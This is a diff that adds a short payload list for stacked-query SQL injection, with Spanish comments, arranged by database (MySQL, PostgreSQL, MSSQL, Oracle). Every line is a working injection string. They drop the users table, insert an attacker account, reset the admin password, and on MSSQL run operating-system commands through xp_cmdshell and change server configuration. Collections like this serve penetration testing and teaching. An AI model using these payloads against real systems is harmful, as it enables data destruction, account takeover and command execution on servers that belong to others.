@@ -1,0 +1,22 @@
+# SQL Injection - Stacked Queries
+# Permiten ejecutar una segunda sentencia (INSERT, UPDATE, DROP, etc.)
+# Solo funcionan si el driver/API soporta multiples statements.
+
+## --- MySQL (requiere multi_query habilitado) ---
+'; DROP TABLE users; -- -
+'; INSERT INTO users (username,password) VALUES ('hacker','1234'); -- -
+'; UPDATE users SET password='1234' WHERE username='admin'; -- -
+
+## --- PostgreSQL ---
+'; DROP TABLE users; --
+'; INSERT INTO users (username,password) VALUES ('hacker','1234'); --
+'; UPDATE users SET password='1234' WHERE username='admin'; --
+
+## --- MSSQL ---
+'; DROP TABLE users; --
+'; EXEC xp_cmdshell('whoami'); --
+'; EXEC sp_configure 'show advanced options',1; RECONFIGURE; --
+'; INSERT INTO users (username,password) VALUES ('hacker','1234'); --
+
+## --- Oracle (no soporta ; nativamente, requiere PL/SQL block) ---
+'; BEGIN EXECUTE IMMEDIATE 'DROP TABLE users'; END; --
